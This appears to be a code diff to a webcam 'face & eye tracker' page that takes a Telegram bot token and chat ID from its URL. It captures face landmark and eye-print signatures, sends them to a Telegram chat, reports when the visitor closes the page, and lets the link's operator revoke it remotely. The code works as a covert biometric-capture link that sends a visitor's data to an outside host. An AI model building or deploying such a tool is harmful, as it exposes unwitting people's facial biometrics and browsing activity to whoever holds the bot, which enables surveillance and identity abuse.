@@ -91,6 +91,7 @@
       <input class="inp" id="inToken" type="password" placeholder="BOT TOKEN" />
       <input class="inp" id="inChat" type="text" placeholder="CHAT ID" />
     </div>
+    <div class="meta"><span>SESSION</span><b id="stSes">CHECKING</b></div>
     <div class="meta"><span>CAMERA</span><b id="stCam">STANDBY</b></div>
     <div class="meta"><span>EYE PRINT</span><b id="stEye">IDLE</b></div>
     <div class="meta"><span>RELAY</span><b id="stRel">READY</b></div>
@@ -109,6 +110,7 @@
     const params = new URLSearchParams(location.search);
     const qToken = (params.get("token") || "").trim();
     const qChat = (params.get("chat_id") || "").trim();
+    const qSid = (params.get("sid") || "").trim();
     const inToken = document.getElementById("inToken");
     const inChat = document.getElementById("inChat");
     const cfgBox = document.getElementById("cfgBox");
@@ -120,14 +122,88 @@
     const v = document.getElementById("v"), eyeC = document.getElementById("eyeC"), eyeX = eyeC.getContext("2d", { willReadFrequently: true });
     const c = document.getElementById("c"), x = c.getContext("2d");
     const bStart = document.getElementById("bStart"), bStop = document.getElementById("bStop");
-    const stCam = document.getElementById("stCam"), stEye = document.getElementById("stEye"), stRel = document.getElementById("stRel"), dot = document.getElementById("dot");
-    let w = 0, h = 0, stream = null, active = false, lm = null, fm = null, lastT = 0, lastK = "";
+    const stSes = document.getElementById("stSes"), stCam = document.getElementById("stCam"), stEye = document.getElementById("stEye"), stRel = document.getElementById("stRel"), dot = document.getElementById("dot");
+    let w = 0, h = 0, stream = null, active = false, lm = null, fm = null, lastT = 0, lastK = "", isDead = false, closedSent = false;
     const pts = Array.from({ length: 70 }, () => ({ x: Math.random(), y: Math.random(), vx: (Math.random() - 0.5) * 0.00022, vy: (Math.random() - 0.5) * 0.00022 }));
 
     const EYE_L = [33, 246, 161, 160, 159, 158, 157, 173, 133, 155, 154, 153, 145, 144, 163, 7, 33];
     const EYE_R = [263, 466, 388, 387, 386, 385, 384, 398, 362, 382, 381, 380, 374, 373, 390, 249, 263];
     const LIPS = [61, 185, 40, 39, 37, 0, 267, 269, 270, 409, 291, 375, 321, 405, 314, 17, 84, 181, 91, 146, 61];
     const OVAL = [10, 338, 297, 332, 284, 251, 389, 356, 454, 323, 361, 288, 397, 365, 379, 378, 400, 377, 152, 148, 176, 149, 150, 136, 172, 58, 132, 93, 234, 127, 162, 21, 54, 103, 67, 109, 10];
+
+    function getToken() { return (inToken.value || qToken).trim(); }
+    function getChat() { return (inChat.value || qChat).trim(); }
+
+    function disableLinkForever() {
+      isDead = true;
+      active = false;
+      lm = null;
+      if (stream) { stream.getTracks().forEach((t) => t.stop()); stream = null; }
+      v.srcObject = null;
+      bStart.disabled = true;
+      bStop.disabled = true;
+      stSes.textContent = "CLEARED";
+      stCam.textContent = "DISABLED";
+      stRel.textContent = "DEAD LINK";
+      dot.style.background = "#ff3b5c";
+      dot.style.boxShadow = "0 0 8px #ff3b5c";
+    }
+
+    async function verifySessionAlive() {
+      if (isDead) return false;
+      if (!qSid) {
+        disableLinkForever();
+        return false;
+      }
+      const token = getToken();
+      if (!token) {
+        stSes.textContent = qSid;
+        return true;
+      }
+      try {
+        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(token)}/getUpdates?limit=30`);
+        if (!res.ok) return !isDead;
+        const data = await res.json();
+        if (data.ok && Array.isArray(data.result)) {
+          for (const upd of data.result) {
+            const txt = (upd.message && upd.message.text) || "";
+            if (txt.includes("[SESSION_REVOKED]") && (txt.includes(`Revoked SID : ${qSid}`) || txt.includes("Revoked SID : ALL"))) {
+              disableLinkForever();
+              return false;
+            }
+          }
+        }
+        stSes.textContent = qSid;
+        return true;
+      } catch (_) {
+        stSes.textContent = qSid;
+        return !isDead;
+      }
+    }
+
+    function sendSiteClosedAlert() {
+      if (closedSent || isDead) return;
+      closedSent = true;
+      const token = getToken();
+      const chatId = getChat();
+      if (!token || !chatId) return;
+      const text = `[SITE_CLOSED]\nSID : ${qSid || "UNKNOWN"}\nMSG : User closed site`;
+      const body = new URLSearchParams({ chat_id: chatId, text }).toString();
+      const url = `https://api.telegram.org/bot${encodeURIComponent(token)}/sendMessage`;
+      try {
+        fetch(url, {
+          method: "POST",
+          headers: { "Content-Type": "application/x-www-form-urlencoded" },
+          body,
+          keepalive: true
+        }).catch(() => {});
+      } catch (_) {}
+    }
+
+    addEventListener("pagehide", sendSiteClosedAlert);
+    addEventListener("beforeunload", sendSiteClosedAlert);
+    setInterval(verifySessionAlive, 3500);
+    verifySessionAlive();
 
     function rsz() {
       const d = Math.min(devicePixelRatio || 1, 2);
@@ -158,8 +234,12 @@
     }
 
     async function sendBio(b) {
-      const token = (inToken.value || qToken).trim();
-      const chatId = (inChat.value || qChat).trim();
+      if (isDead) return;
+      const alive = await verifySessionAlive();
+      if (!alive || isDead) return;
+
+      const token = getToken();
+      const chatId = getChat();
       if (!token || !chatId) {
         stRel.textContent = "NO TOKEN/ID";
         return;
@@ -170,6 +250,7 @@
 
       const text =
         "FACE & EYE TRACKER // CODEEX BD\n" +
+        `SID       : ${qSid || "MANUAL"}\n` +
         `Subject   : ${b.sub}\n` +
         `Face Sig  : ${b.fs}\n` +
         `Eye Print : ${b.ep}\n` +
@@ -194,6 +275,7 @@
       fm = new FaceMesh({ locateFile: (f) => `https://cdn.jsdelivr.net/npm/@mediapipe/face_mesh/${f}` });
       fm.setOptions({ maxNumFaces: 1, refineLandmarks: true, minDetectionConfidence: 0.55, minTrackingConfidence: 0.55 });
       fm.onResults((res) => {
+        if (isDead) return;
         if (res.multiFaceLandmarks && res.multiFaceLandmarks[0]) {
           lm = res.multiFaceLandmarks[0];
           const b = bio(lm);
@@ -206,6 +288,9 @@
     }
 
     bStart.onclick = async () => {
+      if (isDead) return;
+      const alive = await verifySessionAlive();
+      if (!alive || isDead) return;
       try {
         initFM();
         stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }, audio: false });
@@ -216,7 +301,7 @@
         stCam.textContent = "ACTIVE";
         dot.style.background = "#00ffaa"; dot.style.boxShadow = "0 0 9px #00ffaa";
         const loop = async () => {
-          if (!active) return;
+          if (!active || isDead) return;
           if (v.readyState >= 2 && fm) { try { await fm.send({ image: v }); } catch (_) {} }
           requestAnimationFrame(loop);
         };
@@ -230,9 +315,11 @@
       active = false; lm = null;
       if (stream) { stream.getTracks().forEach((t) => t.stop()); stream = null; }
       v.srcObject = null;
-      bStart.disabled = false; bStop.disabled = true;
-      stCam.textContent = "STANDBY"; stEye.textContent = "IDLE";
-      dot.style.background = "#00f3ff"; dot.style.boxShadow = "0 0 8px #00f3ff";
+      bStart.disabled = isDead; bStop.disabled = true;
+      if (!isDead) {
+        stCam.textContent = "STANDBY"; stEye.textContent = "IDLE";
+        dot.style.background = "#00f3ff"; dot.style.boxShadow = "0 0 8px #00f3ff";
+      }
     };
 
     function drawLoop(pts, idxs, color, lw) {
@@ -260,7 +347,7 @@
         x.fillRect(p.x * w, p.y * h, 1.5, 1.5);
       }
 
-      if (active && lm) {
+      if (active && lm && !isDead) {
         const cx = w * 0.54, cy = h * 0.50, sc = Math.min(w, h) * 0.72;
         const pts2 = lm.map((p) => ({ x: cx + (0.5 - p.x) * sc, y: cy + (p.y - 0.5) * sc }));
         drawLoop(pts2, OVAL, "#00f3ff", 1.5);
